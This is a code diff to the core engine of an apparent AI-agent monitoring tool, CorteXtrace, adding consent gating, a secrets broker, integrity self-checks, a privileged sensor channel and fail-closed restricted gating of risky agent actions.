@@ -1,19 +1,29 @@
 import { createHash, randomBytes, randomUUID } from 'node:crypto';
-import { existsSync, mkdirSync, readFileSync, renameSync, writeFileSync, createWriteStream, chmodSync, rmSync } from 'node:fs';
+import { existsSync, mkdirSync, readFileSync, renameSync, writeFileSync, createWriteStream, chmodSync, rmSync, statfsSync } from 'node:fs';
 import { homedir, userInfo, platform, release, arch, cpus, totalmem, tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { EventEmitter } from 'node:events';
 import { execFileSync } from 'node:child_process';
-import { ConfigStore, checkChange, configProblems, gateModeFor, SYSTEM_CHANGE, type Config, type ChangeContext } from './config.ts';
+import { ConfigStore, managedConfigPath, checkChange, configProblems, gateModeFor, internalHostAllowed, SYSTEM_CHANGE, type Config, type ChangeContext, type ReportSchedule } from './config.ts';
 import { stringify as yamlStringify } from 'yaml';
 import { Gate, type GateResult } from '../gate/gate.ts';
+import { ComplianceService } from '../compliance/service.ts';
+import { MarketplaceService } from '../marketplace/service.ts';
 import { PolicyStore } from '../gate/policy-store.ts';
 import { killTree } from '../gate/kill.ts';
+import { startFleetLink, fleetDir } from '../fleet/link.ts';
+import { IntegrityMonitor, verifyManifest, type IntegrityResult } from '../fleet/integrity.ts';
+import { heartbeat, readRestarts } from '../fleet/watchdog.ts';
+import { createPublicKey } from 'node:crypto';
 import { ACTION_TARGET_MAX, actionFromEvent, actionRequestSchema, type ActionInput, type ActionRequest } from '../gate/action.ts';
 import { evaluate, policyMatches, parsePolicies, type GatePolicy } from '../gate/policy.ts';
 import type { Approval } from '../gate/approvals.ts';
 import { EgressPolicy, EGRESS_TEMPLATES } from '../egress/egress.ts';
 import { EgressProxy, type ProxySession } from '../egress/proxy.ts';
+import { SecretsHub, type DetectionInput } from '../broker/hub.ts';
+import { BrokerError } from '../broker/broker.ts';
+import type { Sealer } from '../egress/ca.ts';
+import type { VaultConnector } from '../contracts/connectors.ts';
 import { configAuditEntry } from './governance.ts';
 import { AuditLog } from '../storage/audit.ts';
 import { shipAnchors, verifyAudit, type RemoteAnchorConfig, type SendOutcome } from './remote-anchor.ts';
@@ -30,17 +40,31 @@ import { AdapterRegistry, scanMcpConfigs, genericEvent } from '../adapters/regis
 import type { HookContext, HookDecision } from '../adapters/types.ts';
 import { normalizeOtlpLogs, normalizeOtlpMetrics, normalizeOtlpTraces } from '../adapters/otlp.ts';
 import { Detector, summaryOf, effectivePolicies } from '../detection/detector.ts';
+import { Advanced } from './advanced.ts';
 import { computeRisk } from '../detection/risk.ts';
+import { attackIds } from '../detection/mitre.ts';
 import { AlertManager } from '../detection/alerts.ts';
 import { DEFAULT_POLICIES, evaluatePolicies } from '../detection/policy.ts';
 import type { AlertRow } from '../storage/db.ts';
+import { buildReport, incidentStats, resolveBranding } from '../renderer/ui/report.ts';
+import { localPostureFactors, localPostureInput, scorePosture } from '../renderer/ui/posture.ts';
+import { dueSchedules, deliverReport, periodDays, readState, writeState, lastSlot } from './report-schedule.ts';
 import { Supervisor, type AgentHint, type Collector } from '../collectors/supervisor.ts';
 import { createOsProbe, type OsProbe } from '../collectors/os.ts';
 import { ProcessTracker, NetworkCollector } from '../collectors/process.ts';
 import { FilesystemCollector, type WatchTarget } from '../collectors/filesystem.ts';
+import { SensorManager } from '../sensor/manager.ts';
+import { loadSensorTrust } from '../sensor/trust.ts';
+import { buildSensorReport } from '../sensor/report.ts';
+import { HookIntegrity } from './hook-integrity.ts';
 import { SupplyService } from '../supply/service.ts';
+import { shimCommand, type ShimCommand } from '../supply/mcp.ts';
+import { Governance, type GovernanceOptions } from '../governance/service.ts';
+import { isRisky } from '../gate/action.ts';
+import { Integrations } from '../integrations/index.ts';
+import { dnsLookupName } from '../detection/correlation.ts';
 
-export const VERSION = '0.1.0';
+export const VERSION = '2.0.0-beta.1';
 const QUEUE_LIMIT = 50_000;
 const BATCH = 1000;
 
@@ -48,19 +72,30 @@ type Pending = EventInput & { agent_hint?: AgentHint; adapter_id?: string };
 
 export interface EngineOptions {
   dataDir: string;
+  /** how agents launch the MCP shim (shimCommand in supply/mcp.ts); null = not in this build; absent = CORTEXTRACE_CLI */
+  shim?: ShimCommand | null;
   /** disable OS collectors (tests, headless ingest-only) */
   collectors?: boolean;
   probe?: OsProbe;
   notify?: (a: AlertRow, d: Detection) => void;
   home?: string;
+  /** managed settings file (item 49); undefined = the OS default location, null = none */
+  managedConfig?: string | null;
   /** headless engine (cli.ts): enables the CLI control path over the user-only socket. Never set by the desktop app. */
   headless?: boolean;
+  /** WS-A: seals connector credentials and the CA key (Electron safeStorage); null = ACL'd 0600 files */
+  sealer?: Sealer | null;
+  sealWarning?: string | null;
+  /** tests: replaces the vault connector factory */
+  connectorFactory?: (vaultId: string, c: any) => VaultConnector;
   /** registry, OSV and threat-intel fetches (tests inject an offline or scripted fetcher) */
   supplyFetch?: (url: string, init?: RequestInit) => Promise<Response>;
   /** tests only: extra CA (PEM) trusted by the pinned registry fetcher */
   supplyPinCa?: string;
   /** signature tool runner for agent identity checks (tests) */
   identityExec?: (file: string, args: string[]) => Promise<string>;
+  /** WS-D governance: key protector (safeStorage on the desktop), fleet transport, notification channels, replica store */
+  governance?: GovernanceOptions;
 }
 
 /** User-only local socket: Unix domain socket in a 0700 directory, or a named pipe on Windows. */
@@ -145,19 +180,29 @@ export class Engine extends EventEmitter {
   readonly metrics = new Metrics();
   readonly registry: AdapterRegistry;
   readonly detector: Detector;
+  /** WS-G: anomaly, canaries, usage, browser automation, rollback snapshots, sandbox */
+  readonly adv: Advanced;
   readonly alerts: AlertManager;
   readonly policies: PolicyStore;
+  readonly compliance: ComplianceService;
+  readonly marketplace: MarketplaceService;
   readonly gate: Gate;
   readonly egress: EgressPolicy;
   /** WS-B: MCP inventory and shim, package checks, injection taint, classification, git, LLM, identity, threat intel */
   readonly supply: SupplyService;
   readonly proxy: EgressProxy;
+  /** WS-A: secrets broker, vault credentials, redaction, local CA, correlation (items 5 to 8) */
+  readonly hub: SecretsHub;
+  /** WS-E: SIEM export, identity, notifications, posture, mail, labels, inventory, accounts */
+  readonly connectors: Integrations;
   /** set by the desktop app: a human can answer held actions here; notified when an action is held or resolved */
   gateUi: { attached: boolean; held: (a: Approval) => void; resolved: (a: Approval) => void } = { attached: false, held: () => {}, resolved: () => {} };
   private blocked: { id: string; ts: number; session_id: string; agent_type: string; host: string; port: number; reason: string; requested: string | null }[] = [];
   private dohFlagged = new Set<string>();
   readonly tokens: { api: string; ingest: string; issued_at: number };
   readonly audit: AuditLog;
+  /** consent gate, escalation, backups and retention (WS-D, items 76 to 79 and 81) */
+  readonly gov: Governance;
   readonly home: string;
   readonly headless: boolean;
   /** random per-installation id (device.json), used with the remote anchor receiver; M4 enrolment maps it to the issued identity */
@@ -171,6 +216,10 @@ export class Engine extends EventEmitter {
   tracker: ProcessTracker | null = null;
   fs: FilesystemCollector | null = null;
   supervisor: Supervisor | null = null;
+  /** privileged endpoint sensor channel (items 62 to 75): inert unless sensor.enabled and started with trust material */
+  readonly sensor: SensorManager;
+  /** item 38: the canary matcher sets this to be told about every DNS lookup the sensor reports */
+  canaryDns: ((host: string, pid: number | null, at: number) => void) | null = null;
 
   private queue: Pending[] = [];
   private flushTimer: NodeJS.Timeout | null = null;
@@ -198,7 +247,7 @@ export class Engine extends EventEmitter {
     this.home = opts.home ?? homedir();
     this.log = new Logger(join(opts.dataDir, 'logs'));
     const freshConfig = !existsSync(join(opts.dataDir, 'config.json'));
-    this.config = new ConfigStore(opts.dataDir);
+    this.config = new ConfigStore(opts.dataDir, opts.managedConfig === undefined ? managedConfigPath() : opts.managedConfig);
     if (freshConfig) this.config.update({ policies: DEFAULT_POLICIES });
     if (this.config.lastError) this.log.error('config', this.config.lastError);
     for (const problem of configProblems(this.cfg())) this.log.error('config', problem);
@@ -206,7 +255,17 @@ export class Engine extends EventEmitter {
     this.headless = !!opts.headless;
     this.deviceId = loadDeviceId(opts.dataDir);
     this.audit = new AuditLog(this.store, join(opts.dataDir, 'audit-anchors.jsonl'));
-    this.config.onAudit = (before, after, ctx, w) => { this.audit.append(configAuditEntry(before, after, ctx, w)); };
+    this.config.onAudit = (before, after, ctx, w) => {
+      const entry = this.audit.append(configAuditEntry(before, after, ctx, w));
+      this.gov.onConfigChange(before, after, ctx, w, entry.seq);
+    };
+    this.gov = new Governance({
+      ...opts.governance, store: this.store, cfg: () => this.cfg(), audit: this.audit, dataDir: opts.dataDir, deviceId: this.deviceId, appVersion: VERSION,
+      emit: (e) => this.enqueue({ ...e, adapter_id: 'cortextrace' }),
+      alert: (id, title, reason, sev) => this.raiseSystemAlert(id, title, reason, sev),
+      log: (m, d) => this.log.warn('governance', m, d), stopped: () => this.stopped,
+      onStateChange: () => { if (this.stopped) return; try { this.refreshHooks(); } catch (e) { this.log.warn('integrations', 'hook refresh after consent change failed', { error: (e as Error).message }); } this.emit('consent', this.gov.consent.state()); this.refreshSensor(); },
+    });
     this.tokens = this.issueTokens();
     this.registry = new AdapterRegistry(this.cfg().custom_agents);
     this.config.onChange((c) => this.registry.setCustom(c.custom_agents));
@@ -217,16 +276,46 @@ export class Engine extends EventEmitter {
       if (next !== gateShape) { gateShape = next; try { this.refreshHooks(); } catch (e) { this.log.warn('integrations', 'hook refresh after gate change failed', { error: (e as Error).message }); } }
     });
     this.detector = new Detector(this.store, () => this.cfg());
+    this.adv = new Advanced(this);
     this.policies = new PolicyStore(this.store);
     this.policies.onIntegrityProblem = (m) => this.raiseSystemAlert('policy.integrity', 'Gate policy failed its integrity check', m);
     this.policies.reload();
     this.gate = this.makeGate(); // closures reach alerts/audit lazily
+    this.marketplace = new MarketplaceService(this);
+    this.compliance = new ComplianceService(this, opts.dataDir, () => this.marketplace.activeMappings());
     this.egress = new EgressPolicy(this.store);
     this.proxy = new EgressProxy({
       decide: (sess, host, port, url) => this.egressDecide(sess, host, port, url),
       onBlocked: (sess, host, port, reason) => this.egressBlocked(sess, host, port, reason),
       onResolved: (host, ips) => this.egress.noteResolved(host, ips),
       selfPorts: () => [this.cfg().api.port, this.cfg().monitoring.otlp.port, this.cfg().egress.port],
+      outbound: (sess, host) => this.hub.outbound(sess, host),
+      onRedaction: (sess, host, hits, dir) => this.hub.onRedaction(sess, host, hits, dir),
+      inspect: (sess, host, port, method, bytes) => this.hub.egress({ session_id: sess.session_id, agent_type: sess.agent_type, pid: sess.root_pid, host, port, bytes, method, via: 'proxy' }, true),
+      intercept: (sess, host) => this.hub.intercept(sess, host),
+    });
+    this.hub = new SecretsHub({
+      store: this.store, cfg: () => this.cfg(), gate: this.gate, deviceId: this.deviceId, dataDir: opts.dataDir, home: this.home,
+      audit: (a) => { this.audit.append(a); }, enqueue: (e) => this.enqueue({ ...e, adapter_id: e.adapter_id ?? e.agent_type }),
+      alert: (ruleId, title, reason, severity, sessionId, agentType) => this.raiseSystemAlert(ruleId, title, reason, severity, sessionId, agentType),
+      detect: (d) => this.raiseDetection(d),
+      probe: () => this.opts.probe ?? null, treeOf: (pid) => (pid != null ? this.tracker?.owner.get(pid) ?? null : null),
+      sealer: opts.sealer ?? null, sealWarning: opts.sealWarning ?? null, writeSecret: (f, c) => writeSecretFile(f, c),
+      isStopped: () => this.stopped, isKilled: (id) => this.gate.isKilled(id), connectorFactory: opts.connectorFactory,
+      onRedaction: (r) => this.emit('redaction', r),
+    });
+    this.sensor = new SensorManager({
+      deviceId: this.deviceId, cfg: () => this.cfg(), enqueue: (e) => this.enqueue(e), audit: (a) => this.audit.append(a),
+      alert: (id, title, reason, sev) => this.raiseSystemAlert(id, title, reason, sev, null, 'device'), stopped: () => this.stopped, db: this.store.db,
+      dnsObserver: (h, pid, at) => this.canaryDns?.(h, pid, at),
+      fileObserver: (p, pid) => this.hookIntegrity.onFileActivity(p, pid),
+      consentAllows: () => this.gov.gateRestriction() === null,
+      handlers: { wipeSelective: async () => { const r = this.gov.consent.wipeWorkProfile(); if (r.held) throw new Error('a legal hold pauses the wipe'); return { removed: r.deleted }; } },
+    });
+    this.hookIntegrity = new HookIntegrity({
+      adapters: () => this.registry.all(), home: () => this.home, audit: (a) => this.audit.append(a), stopped: () => this.stopped,
+      emit: (e) => this.enqueue({ ...e, adapter_id: 'cortextrace' }), alert: (id, title, reason) => this.raiseSystemAlert(id, title, reason, 'CRITICAL'),
+      escalate: (detail) => { if (this.cfg().consent.device_mode !== 'personal') this.gov.escalations.raise({ trigger: 'protection_disabled', user_id: this.gov.userId, device_id: this.deviceId, caused_by: 'unknown', detail }); },
     });
     this.alerts = new AlertManager(this.store, () => this.cfg(), this.log, join(opts.dataDir, 'alerts.jsonl'), (a, d) => {
       this.opts.notify?.(a, d);
@@ -234,6 +323,7 @@ export class Engine extends EventEmitter {
     });
     this.supply = new SupplyService({
       store: this.store, cfg: () => this.cfg(), home: this.home, dataDir: opts.dataDir, deviceId: this.deviceId,
+      shim: opts.shim === undefined ? shimCommand(process.env, null) : opts.shim,
       audit: (a) => { this.audit.append(a); },
       alert: (ruleId, title, reason, severity, sessionId, agentType) => this.raiseSystemAlert(ruleId, title, reason, severity, sessionId, agentType),
       enqueue: (e) => this.enqueue(e as Pending),
@@ -243,6 +333,7 @@ export class Engine extends EventEmitter {
       learnedHosts: (t) => this.egress.learned(t).map((l) => l.host),
       fetch: opts.supplyFetch, pinCa: opts.supplyPinCa, identityExec: opts.identityExec,
     });
+    this.connectors = new Integrations(this);
   }
 
   cfg(): Config {
@@ -255,14 +346,17 @@ export class Engine extends EventEmitter {
       audit: (a) => { this.audit.append(a); },
       alert: (ruleId, title, reason, severity, sessionId, agentType) => this.raiseSystemAlert(ruleId, title, reason, severity, sessionId, agentType),
       emit: (e) => this.enqueue({ ...e, adapter_id: e.agent_type }),
+      integrityFailure: () => this.selfIntegrity?.failure() ?? null,
       hasApprover: () => this.gateUi.attached,
-      onHeld: (a) => { this.emit('gate.held', a); this.gateUi.held(a); },
+      onHeld: (a) => { this.emit('gate.held', a); this.gateUi.held(a); this.connectors.track('approval.cards', () => this.connectors.notify.onApprovalHeld(a)); },
       onResolved: (a) => { this.emit('gate.resolved', a); this.gateUi.resolved(a); },
       killSession: (id, ctx) => this.killSession(id, ctx),
+      extraHits: (e) => this.connectors.gateHits(e),
       onAccessGranted: (a, ctx) => this.grantAccess(a, ctx),
       checks: (req, ev) => this.supply.gateChecks(req, ev),
       classify: (req) => this.supply.classify(req),
       decided: (req, r) => this.supply.decided(req, r),
+      extra: (req, ev) => this.adv.gateExtra(req, ev),
     });
   }
 
@@ -313,7 +407,8 @@ export class Engine extends EventEmitter {
     return {
       apiBase: `http://127.0.0.1:${c.api.port}`, ingestHeaderFile: this.ingestHeaderFile, otlpBase: `http://127.0.0.1:${c.monitoring.otlp.port}`,
       unixSocket: !c.api.tcp_enabled && c.api.socket_enabled && process.platform !== 'win32' ? socketPath(this.opts.dataDir) : null,
-      failClosed: c.features.gate && mode !== 'observe' && c.gate.fail_mode === 'closed_for_risky',
+      // restricted mode (consent withdrawn or not yet given on a managed device) fails closed too
+      failClosed: c.features.gate && ((mode !== 'observe' && c.gate.fail_mode === 'closed_for_risky') || this.gov.gateRestriction() !== null),
       holdSeconds: c.gate.timeout_s,
     };
   }
@@ -322,12 +417,14 @@ export class Engine extends EventEmitter {
   start() {
     if (this.opts.collectors !== false) {
       const probe = this.opts.probe ?? createOsProbe();
+      this.opts.probe = probe; // the broker's caller check reads it too
       const cfg = () => this.cfg().monitoring;
       this.tracker = new ProcessTracker(probe, this.registry, () => cfg().process);
       const net = new NetworkCollector(probe, this.tracker, () => cfg().network, () => [this.cfg().api.port, this.cfg().monitoring.otlp.port]);
       this.fs = new FilesystemCollector(() => this.watchTargets(), () => cfg().filesystem, (p) => this.wasRecentlyReported(p));
       const collectors: Collector[] = [this.tracker, net, this.fs];
-      this.supervisor = new Supervisor(collectors, (e) => this.enqueue(e), this.log, this.metrics, () => this.cfg().monitoring.paused);
+      // Collectors do not run before consent on managed devices, and stop on withdrawal (item 76, M4 exit criterion).
+      this.supervisor = new Supervisor(collectors, (e) => this.enqueue(e), this.log, this.metrics, () => this.cfg().monitoring.paused || !this.gov.consent.collecting());
       this.supervisor.start();
     }
     const every = (ms: number, fn: () => void) => {
@@ -337,33 +434,140 @@ export class Engine extends EventEmitter {
     };
     this.discoverInstalled();
     this.refreshHooks();
+    // item 31: hooks removed or altered by anything but CorteXtrace are a CRITICAL protection_disabled (also checked on the sensor's file events)
+    this.hookIntegrity.rebaseline();
+    every(15_000, () => this.hookIntegrity.check());
+    void this.hub.broker.sweep().catch((e) => this.log.warn('broker', 'startup lease sweep failed', { error: (e as Error).message }));
+    try { this.hub.scanRawKeys(); } catch (e) { this.log.warn('broker', 'raw-key scan failed', { error: (e as Error).message }); }
+    every(this.cfg().broker.health_interval_s * 1000, () => void this.hub.broker.healthCheck().catch(() => {}));
+    every(6 * 3600_000, () => this.hub.scanRawKeys());
     every(this.cfg().audit.anchor_interval_s * 1000, () => this.anchorAudit());
     every(60_000, () => void this.shipAnchors());
+    every(60_000, () => this.runReportSchedules());
     every(24 * 3600_000, () => void this.verifyAudit());
+    every(24 * 3600_000, () => { if (!this.stopped) void this.compliance.snapshotAll().catch((e: Error) => { if (!this.stopped) this.log.warn('compliance', 'daily snapshot failed', { error: e.message }); }); });
     every(this.cfg().monitoring.discovery_interval_ms, () => this.discoverInstalled());
     every(3600_000, () => this.retention());
+    every(60_000, () => void this.gov.tick().catch((e) => this.log.error('governance', 'tick failed', { error: (e as Error).message })));
+    every(24 * 3600_000, () => this.gov.retention());
     every(24 * 3600_000, () => this.integrity());
     every(10_000, () => this.sample());
     every(30_000, () => this.recomputeAgentRisk());
     this.supply.start(every);
-    this.log.info('engine', 'started', { version: VERSION, data_dir: this.opts.dataDir });
+    this.fleetLink = startFleetLink(this, { dir: fleetDir(this.opts.dataDir), version: VERSION });
+    this.startIntegrity();
+    this.connectors.start();
+    this.refreshSensor();
+    this.log.info('engine', 'started', { version: VERSION, data_dir: this.opts.dataDir, fleet: !!this.fleetLink });
   }
+
+  /**
+   * Items 62, 69, 70, 75, 76 (WSH-20, WSH-22): the one place the privileged sensor channel is started or stopped. It runs at engine start and again
+   * whenever consent or the applied privileged bundle changes. The channel opens only when sensor.enabled, the device is in managed mode, the
+   * consent gate allows (notice acknowledged, not restricted), fleet keys, a pinned sensor install key and a given consent record exist; the
+   * activation itself is verified again by the sensor manager and the sensor. Otherwise it is stopped (fail closed).
+   */
+  refreshSensor() {
+    if (this.stopped || !this.sensor) return;
+    try {
+      const { device_id: _d, audit_seq: _a, tier: _t, ...rec } = this.gov.consent.latest() ?? ({} as never); // the record exactly as signed (the wire schema is strict)
+      const r = this.cfg().sensor.enabled && this.gov.gateRestriction() === null
+        ? loadSensorTrust({ dataDir: this.opts.dataDir, fleetDir: fleetDir(this.opts.dataDir), deviceMode: this.cfg().consent.device_mode, osUser: this.gov.userId, engineVersion: VERSION,
+          consentKeyPem: this.gov.keys.publicKeyPem(), consentRecord: 'consent_id' in rec ? JSON.stringify(rec) : null })
+        : null;
+      if (!r || !r.ok) { this.sensor.stop(); return; }
+      if (r.trust.consent === null) this.sensor.stop();
+      else if (this.sensor.running) this.sensor.update({ bundle: r.trust.bundle, consent: r.trust.consent });
+      else this.sensor.start(r.trust);
+    } catch (e) { this.log.warn('sensor', 'sensor refresh failed; the channel stays closed', { error: (e as Error).message }); this.sensor.stop(); }
+  }
+
+  /** Items 63, 71, 73, 75: what this device tells the fleet. Only a managed device whose user has acknowledged the notice reports (item 63: inventory only after consent). */
+  sensorReport() {
+    if (this.stopped || this.cfg().consent.device_mode !== 'managed' || this.gov.gateRestriction() !== null) return null;
+    return buildSensorReport({ db: this.store.db, deviceId: this.deviceId, status: this.sensor.status(), withInventory: true });
+  }
+
+  /** item 31: notices hook entries removed or altered outside CorteXtrace */
+  readonly hookIntegrity: HookIntegrity;
 
   /** true from the start of stop(): work deferred from engine events must check it before touching the store */
   stopped = false;
+  fleetLink: ReturnType<typeof startFleetLink> = null;
+  selfIntegrity: IntegrityMonitor | null = null;
 
-  async stop() {
+  /**
+   * Item 31 (user space): when a managed install ships `<data>/fleet/integrity.json` ({ root, signed manifest, publisher_pem }),
+   * the app files and config.json are checked now and every 10 minutes. A mismatch is a CRITICAL audit entry, alert and
+   * `integrity_failed` event, and the gate refuses risky actions until it is repaired. Personal installs have no such file: unchanged.
+   * The watchdog's restart records (restarts.jsonl, same directory) are audited here too.
+   */
+  private startIntegrity() {
+    const dir = fleetDir(this.opts.dataDir);
+    const sys = { type: 'system' as const, id: 'self-protect', role: null, via: 'engine' };
+    try {
+      const restarts = readRestarts(dir, Number(this.audit.kvGet('watchdog.cursor') ?? 0));
+      for (const r of restarts.entries) this.audit.append({ actor: sys, action: 'protection.engine_restarted', category: 'protection', target: 'engine', reason: String(r.cause ?? r.event), after: { ...r, severity: r.event === 'gave_up' ? 'HIGH' : 'INFO' } });
+      this.audit.kvSet('watchdog.cursor', String(restarts.next));
+    } catch { /* no watchdog records */ }
+    const f = join(dir, 'integrity.json');
+    if (!existsSync(f)) return;
+    try {
+      const cfg = JSON.parse(readFileSync(f, 'utf8')) as { root: string; signed: never; publisher_pem: string };
+      const manifest = verifyManifest(cfg.signed, createPublicKey(cfg.publisher_pem));
+      if (!manifest) throw new Error('the integrity manifest signature is invalid');
+      this.selfIntegrity = new IntegrityMonitor({ root: cfg.root, manifest, configFile: this.config.path, stateFile: join(dir, 'integrity-state.json'), onChange: (r) => this.onIntegrity(r) });
+      this.config.onChange(() => this.selfIntegrity?.rebaselineConfig());
+      this.selfIntegrity.start();
+      const hb = setInterval(() => { try { heartbeat(dir); } catch { /* watchdog dir missing */ } }, 5_000);
+      hb.unref();
+      this.timers.push(hb);
+    } catch (e) {
+      // an unreadable or forged manifest is itself a failed check: fail closed
+      this.selfIntegrity = new IntegrityMonitor({ root: dir, manifest: { version: 1, created_at: 0, files: { 'integrity.json': '0'.repeat(64) } }, onChange: (r) => this.onIntegrity(r) }).start();
+      this.log.error('integrity', 'manifest unusable', { error: (e as Error).message });
+    }
+  }
+
+  private onIntegrity(r: IntegrityResult) {
+    if (this.stopped) return;
+    const sys = { type: 'system' as const, id: 'self-protect', role: null, via: 'engine' };
+    if (r.ok) { this.audit.append({ actor: sys, action: 'integrity.restored', category: 'protection', target: 'engine', after: { severity: 'INFO' } }); return; }
+    this.audit.append({ actor: sys, action: 'integrity.failed', category: 'protection', target: 'engine', reason: r.findings.map((f) => `${f.component}: ${f.detail}`).join('; '), after: { severity: 'CRITICAL', findings: r.findings } });
+    this.raiseSystemAlert('integrity.failed', 'CorteXtrace failed its integrity check', `${r.findings.map((x) => `${x.component} (${x.detail})`).join(', ')}. Risky agent actions are refused until this is repaired.`, 'CRITICAL');
+    for (const x of r.findings) this.enqueue({ event_type: 'integrity_failed', source: 'engine', agent_type: 'cortextrace', adapter_id: 'cortextrace', session_id: null, severity: 'CRITICAL', payload: { component: x.component.slice(0, 64), expected_sha256: x.expected && /^[0-9a-f]{64}$/.test(x.expected) ? x.expected : null, actual_sha256: x.actual && /^[0-9a-f]{64}$/.test(x.actual) ? x.actual : null, detail: x.detail } } as never);
+  }
+
+  async stop(onStep: (step: string) => void = () => {}) {
+    // Each step reports its duration, so a slow shutdown names its cause (the app bounds the whole stop at 15 s).
+    let t0 = Date.now();
+    const done = (name: string) => { const now = Date.now(); onStep(`engine ${name} ${now - t0} ms`); t0 = now; };
     this.stopped = true;
     // Held gate actions resolve first, and their records are written before anything is flushed or closed.
+    this.sensor.stop();
     this.gate.shutdown();
+    this.adv.stopAll();
     await new Promise((r) => setImmediate(r));
+    done('gate');
+    this.fleetLink?.stop();
+    this.selfIntegrity?.stop();
+    done('fleet+integrity');
+    // Leases end with the engine: dynamic credentials are revoked at the vault (bounded: a slow vault cannot hold shutdown).
+    await Promise.race([this.hub.shutdown().catch(() => {}), new Promise((r) => setTimeout(r, 5000).unref())]);
+    done('hub');
     for (const t of this.timers) clearInterval(t);
     this.timers = [];
     this.supervisor?.stop();
+    done('supervisor');
+    await this.connectors.stop();
+    done('connectors');
     if (this.flushTimer) clearTimeout(this.flushTimer);
     await this.flush();
+    done('flush');
     try { this.audit.anchor(); } catch (e) { this.log.warn('audit', 'final anchor failed', { error: (e as Error).message }); }
+    done('anchor');
     this.store.close();
+    done('store');
   }
 
   // ---------- ingest ----------
@@ -371,6 +575,11 @@ export class Engine extends EventEmitter {
     this.metrics.inc('events.received');
     if (this.cfg().monitoring.paused) {
       this.metrics.inc('events.paused_discarded');
+      return;
+    }
+    if (!this.gov.allows(e.event_type)) {
+      // Consent gate: nothing that needs consent is recorded before it is given or after it is withdrawn.
+      this.metrics.inc('events.consent_withheld');
       return;
     }
     if (this.queue.length >= QUEUE_LIMIT) {
@@ -416,7 +625,7 @@ export class Engine extends EventEmitter {
       } else if (preview) {
         if (req) {
           // Pre-execution gate (item 1): waits here for held actions; the agent's hook waits with us.
-          const r = await this.gate.decide({ ...req, device_id: this.deviceId }, { event: preview.event, signal, event_id: preview.event.event_id });
+          const r = await this.gateDecide({ ...req, device_id: this.deviceId }, { event: preview.event, signal, event_id: preview.event.event_id });
           results.push(r);
           pending.event_id = preview.event.event_id;
           pending.decision = r.decision;
@@ -441,7 +650,19 @@ export class Engine extends EventEmitter {
       this.raiseSystemAlert('gate.oversized_field', 'Gated action with an over-long field', 'An action submitted to /gate/decide had a field longer than its limit and was refused.', 'HIGH');
     }
     if (!parsed.success) throw new HttpError(422, parsed.error.issues.slice(0, 5).map((i) => `${i.path.join('.')}: ${i.message}`).join('; '));
-    return this.gate.decide({ ...parsed.data, user_id: null, device_id: this.deviceId, classification: null }, { signal });
+    return this.gateDecide({ ...parsed.data, user_id: this.connectors.accounts.binding(parsed.data.session_id)?.user_id ?? null, device_id: this.deviceId, classification: null }, { signal });
+  }
+
+  /**
+   * Restricted mode (WS-D): while consent is pending or withdrawn on a managed device, agents may run read-only
+   * actions only. Nothing about the action is recorded (no consent to collect); a counter shows the volume.
+   */
+  private gateDecide(req: ActionInput, opts: Parameters<Gate['decide']>[1]): Promise<GateResult> {
+    const why = this.cfg().features.gate ? this.gov.gateRestriction() : null;
+    if (!why) return this.gate.decide(req, opts);
+    const decision = isRisky(req.kind) ? 'deny' as const : 'allow' as const;
+    this.metrics.inc(`gate.restricted_${decision}`);
+    return Promise.resolve({ decision_id: randomUUID(), decision, would_decision: decision, decided_by: 'mode', mode: 'enforce', severity: 'INFO', risk_score: 0, rule_ids: [], policy_ids: [], reason: why, approval_id: null, latency_ms: 0 });
   }
 
   ingestApiEvents(items: Record<string, any>[]) {
@@ -509,6 +730,7 @@ export class Engine extends EventEmitter {
   private buildEvent(p: Pending): { event: AgentEvent; agent: ReturnType<Engine['resolveAgent']> } | null {
     const agent = this.resolveAgent(p);
     const labels = new Set<string>(p.security_labels ?? []);
+    this.adv.labelCanaryKeys(p.payload, labels); // fingerprints of canary keys, computed before redaction
     const extra = compileUserPatterns(this.cfg().privacy.custom_patterns);
     const payload = redactValue(p.payload ?? {}, labels, extra) as Record<string, unknown>;
     const { agent_hint: _h, adapter_id: _a, ...rest } = p;
@@ -537,6 +759,7 @@ export class Engine extends EventEmitter {
       this.log.warn('pipeline', 'invalid event dropped', { issue: parsed.error.issues[0]?.message, type: p.event_type });
       return null;
     }
+    this.connectors.annotate(parsed.data); // item 51: user_id is engine-assigned
     return { event: parsed.data, agent };
   }
 
@@ -577,7 +800,7 @@ export class Engine extends EventEmitter {
   }
 
   private minimize(e: AgentEvent) {
-    const priv = this.cfg().privacy;
+    const priv = this.gov.effectivePrivacy(this.cfg());
     const p = e.payload as Record<string, any>;
     if (typeof p.prompt === 'string') {
       p.prompt_length ??= p.prompt.length;
@@ -648,12 +871,16 @@ export class Engine extends EventEmitter {
       const extra = this.supply.onEvent(e);
       const out = this.detector.analyze(e);
       if (extra.length) out.detections.push(...extra);
+      try { out.detections.push(...this.adv.analyze(e, out.detections)); } catch (err) { this.log.error('detection', 'advanced detection failed', { error: (err as Error).message }); }
+      this.exposure(e, out.detections);
       if (out.detections.length) {
         const top = out.detections.reduce((a, b) => (severityRank(b.severity) > severityRank(a.severity) ? b : a));
         e.severity = severityRank(top.severity) > severityRank(e.severity) ? top.severity : e.severity;
         e.security_labels = [...new Set([...e.security_labels, ...out.detections.map((d) => d.rule_id)])].slice(0, 64);
         e.risk_score = Math.min(100, Math.max(...out.detections.map((d) => ({ INFO: 0, LOW: 10, MEDIUM: 30, HIGH: 60, CRITICAL: 90 })[d.severity] * d.confidence)));
       }
+      // item 24: ATT&CK / ATLAS ids are engine-assigned from the rules that fired (never taken from ingest)
+      e.attack = attackIds(out.detections.map((d) => d.rule_id), out.detections.flatMap((d) => d.attack ?? []));
       this.minimize(e);
       const withSummary = { ...e, summary: summaryOf(e) };
       events.push(withSummary);
@@ -665,8 +892,8 @@ export class Engine extends EventEmitter {
         const detEvent = makeEvent({
           event_type: d.classification === 'policy_violation' ? 'policy_violation' : 'security_detection', source: 'engine',
           timestamp: e.timestamp, agent_id: e.agent_id, agent_type: e.agent_type, session_id: e.session_id, workspace: e.workspace,
-          process_id: e.process_id, severity: d.severity, correlation_id: e.event_id, risk_score: e.risk_score,
-          payload: { detection_id: d.detection_id, rule_id: d.rule_id, rule_name: d.rule_name, reason: d.reason, evidence: d.evidence, classification: d.classification, confidence: d.confidence, ...(this.supply.detectionDetails.get(d.detection_id) ?? {}) },
+          process_id: e.process_id, severity: d.severity, correlation_id: e.event_id, risk_score: e.risk_score, attack: attackIds([d.rule_id], d.attack ?? []), classification: e.classification,
